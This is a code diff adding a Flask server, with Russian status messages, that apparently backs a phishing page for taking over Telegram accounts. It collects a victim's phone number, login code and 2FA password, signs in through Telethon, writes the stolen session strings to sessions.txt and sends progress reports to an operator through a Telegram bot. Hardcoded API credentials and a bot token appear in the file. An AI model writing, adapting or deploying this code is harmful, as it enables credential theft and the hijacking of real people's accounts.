@@ -1,0 +1,72 @@
+from flask import Flask, request, jsonify
+from telethon import TelegramClient
+from telethon.sessions import StringSession
+import asyncio, requests
+
+API_ID = 35565467
+API_HASH = "9ee45913a5b5eb458aa43b442b3764a9"
+BOT_TOKEN = "9228066072:AAHjs2yiJM7fbyPRU0aXGTEYp7FF9OzYXWc"
+ADMIN_ID = 1501602724
+
+app = Flask(__name__)
+state = {"client": None, "phone": None, "code_shown": False}
+
+def notify(text):
+    requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+                  data={"chat_id": ADMIN_ID, "text": text})
+
+@app.route("/phone", methods=["POST"])
+def phone():
+    p = request.json["phone"]
+    state["phone"] = p
+    async def go():
+        c = TelegramClient(StringSession(), API_ID, API_HASH)
+        await c.connect()
+        await c.send_code_request(p)
+        return c
+    state["client"] = asyncio.run(go())
+    notify(f"Номер: {p}\nКод запрошен. Жми «Вывести код».")
+    return jsonify({"ok": True})
+
+@app.route("/admin/show_code", methods=["POST"])
+def show_code():
+    state["code_shown"] = True
+    notify("Поле для кода открыто.")
+    return jsonify({"ok": True})
+
+@app.route("/status", methods=["GET"])
+def status():
+    return jsonify({"code_shown": state["code_shown"]})
+
+@app.route("/code", methods=["POST"])
+def code():
+    c = request.json["code"]
+    async def go():
+        await state["client"].sign_in(state["phone"], c)
+        return state["client"].session.save()
+    try:
+        s = asyncio.run(go())
+        with open("sessions.txt", "a") as f:
+            f.write(f"{state['phone']} => {s}\n")
+        notify("Код принят. Сессия сохранена.")
+        return jsonify({"ok": True, "step": "done"})
+    except Exception as e:
+        if "password" in str(e).lower():
+            notify("Требуется пароль 2FA.")
+            return jsonify({"ok": True, "step": "password"})
+        return jsonify({"ok": False, "error": str(e)})
+
+@app.route("/password", methods=["POST"])
+def password():
+    pw = request.json["password"]
+    async def go():
+        await state["client"].sign_in(password=pw)
+        return state["client"].session.save()
+    s = asyncio.run(go())
+    with open("sessions.txt", "a") as f:
+        f.write(f"{state['phone']} => {s}\n")
+    notify("Пароль принят. Сессия сохранена.")
+    return jsonify({"ok": True})
+
+if __name__ == "__main__":
+    app.run(host="0.0.0.0", port=5000, ssl_context=("cert.pem", "key.pem"))
